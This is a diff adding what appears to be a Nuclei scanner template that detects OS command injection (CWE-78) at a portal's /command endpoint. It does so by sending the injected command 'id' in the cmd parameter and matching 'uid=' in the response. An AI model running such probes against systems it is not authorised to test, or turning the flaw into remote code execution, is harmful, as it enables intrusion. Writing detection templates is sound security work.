@@ -1,0 +1,21 @@
+id: portal-rce-command-injection
+info:
+  name: Command Injection via /command (shell=True)
+  author: randedet.co
+  severity: critical
+  description: |
+    Parameter cmd dieksekusi oleh shell tanpa validasi, memungkin-kan eksekusi perintah OS.
+  tags: rce,cmdi,portal,custom
+  classification:
+    cwe-id: CWE-78
+  reference:
+    - https://owasp.org/www-community/attacks/Command_Injection
+http:
+  - method: GET
+    path:
+      - "{{BaseURL}}/command?cmd=id"
+    matchers:
+      - type: word
+        part: body
+        words:
+          - "uid="
